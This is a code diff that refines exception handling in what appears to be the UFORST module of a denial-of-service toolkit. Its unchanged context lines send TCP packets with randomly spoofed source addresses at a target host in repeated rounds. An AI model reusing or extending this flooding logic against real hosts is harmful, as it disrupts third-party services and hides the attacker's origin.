@@ -41,7 +41,7 @@ def rstize(ip, sport, rounds):
             IP_p.src = randIP()
             try:
                 IP_p.dst = ip
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [UFORST] Imposible to resolve IP from 'target' -> [Aborting!]\n")
                 break
             TCP_l = TCP()
@@ -54,9 +54,9 @@ def rstize(ip, sport, rounds):
                 send(IP_p/TCP_l, verbose=0)
                 print("[Info] [AI] [UFORST] Firing 'crystalized stones' ["+str(n)+"] -> [CRYSTALIZING!]")
                 time.sleep(1) # sleep time required for balanced sucess
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [UFORST] Failed to engage with 'crystalized stones' ["+str(n)+"]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [UFORST] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class UFORST(object):
@@ -70,7 +70,7 @@ class UFORST(object):
             sport = 443
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -79,7 +79,7 @@ class UFORST(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [UFORST] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
